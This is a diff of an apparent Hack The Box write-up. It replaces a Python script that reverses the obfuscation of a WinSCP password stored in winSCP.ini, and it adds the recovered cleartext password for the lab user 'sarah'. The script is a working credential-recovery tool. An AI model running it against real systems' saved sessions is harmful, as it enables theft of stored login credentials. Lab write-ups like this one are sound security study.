@@ -71,40 +71,72 @@ in the directory C:\Program Files\WinSCP\winSCP.ini
 
 password reversing script ::(WinSCP algorithm)
 ```
-def decrypt(bData):
-    return ~(bData ^ 0xA3) % 256
 
-def decryptWinSCP(hexPassword, sHostname, sUsername):
-    bPassword = bytes.fromhex(hexPassword)
-    
-    # Check version and get length
-    if decrypt(bPassword[0]) == 0xFF: 
-        bPassword = bPassword[1:]
-        iLen = decrypt(bPassword[1])
-    else: 
-        iLen = decrypt(bPassword[0])
-        iOffset = decrypt(bPassword[2])
-        bPassword = bPassword[3 + iOffset:]
-    
-    # Decrypt all bytes to characters
-    sResult = ''
-    for bChar in bPassword:
-        sResult += chr(decrypt(bChar))
-    
-    sResult = sResult[:iLen] # Cut off at the known length
-    
-    # Remove Hostname and Username from the start
-    if (sUsername.lower() + sHostname.lower()) in sResult.lower():
-        return sResult[len(sHostname) + len(sUsername):]
+def decrypt_byte(value):
+    return (~(value ^ 0xA3)) & 0xFF
+
+
+def decrypt_winscp(hex_password, username, hostname):
+    data = bytes.fromhex(hex_password)
+
+    # Decode header
+    flag = decrypt_byte(data[0])
+
+    if flag == 0xFF:
+        version = decrypt_byte(data[1])
+
+        if version == 0x00:
+            length = decrypt_byte(data[2])
+            offset = 3
+        elif version == 0x02:
+            length = (
+                decrypt_byte(data[2]) << 8
+            ) + decrypt_byte(data[3])
+            offset = 4
+        else:
+            raise ValueError("Unsupported WinSCP password version")
+
+        # Read and skip random shift
+        shift = decrypt_byte(data[offset])
+        offset += 1 + shift
+
+        # Decode password data
+        decoded = bytes(
+            decrypt_byte(b)
+            for b in data[offset:offset + length]
+        )
+
+        result = decoded.decode("utf-8")
+
+        # WinSCP uses username + hostname as the key
+        key = username + hostname
+
+        if not result.startswith(key):
+            raise ValueError("Username/hostname key mismatch")
+
+        return result[len(key):]
+
     else:
-        return sResult
+        raise ValueError("Legacy password format requires separate handling")
 
-# Your values
-hex_str = "A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53"
-print(decryptWinSCP(hex_str, "dc.darktrust.htb", "sarah"))
+
+hex_password = (
+    "A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53"
+)
+
+password = decrypt_winscp(
+    hex_password,
+    "sarah",
+    "dc.darktrust.htb"
+)
+
+print("[+] Recovered password:", password)
 ```
 
 creds ::
 ```
 username :: Sarah 
-Password :: 
+Password :: eHZGymcLkQnN7!
+```
+
+
